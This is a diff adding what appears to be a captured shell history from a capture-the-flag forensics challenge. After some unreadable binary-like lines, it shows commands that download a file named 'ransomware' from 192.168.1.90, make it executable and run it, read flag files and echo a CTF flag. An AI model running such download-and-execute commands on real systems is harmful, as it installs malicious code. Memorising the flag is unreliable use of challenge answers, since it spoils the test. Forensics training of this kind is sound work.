@@ -1,0 +1,32 @@
+      4 5YX,1W
+     22 UAEVY
+     38 TCP:^*
+     47 >>NP
+     59 1?@VU^C
+     82 *7#TR\!U)X
+    100 -?@s<V
+    107 @S/<A
+    114 ]91-
+    127 !o :4\
+    148 ^WU;Z
+    164 -;f7h
+    172 0[P-
+    186 +8\A<8!\
+    197 93?e	P
+    205 c'%	1@&q7[i
+    227 <@YBBq [i[]@<>
+    250 1C&06Ji
+    268 68UJ_+Ywhoami
+    285 wget http://192.168.1.90/ransomware
+    321 chmod 777 ransomware 
+    343 ./ransomware 
+    360 cat flag2.txt 
+    375 cd reports/
+    390 cat L00k_th3_history.txt 
+    416 cat monthly_report.txt 
+    440 echo "CTF{y0u_w1ll_n3v3r_c4tch_m3}"
+    476 wget http://192.168.1.90/ransome.jpg
+    516 cat script.sh 
+    531 cd ..
+    537 wget http://192.168.1.90/ransome.jpg
+    574 exit
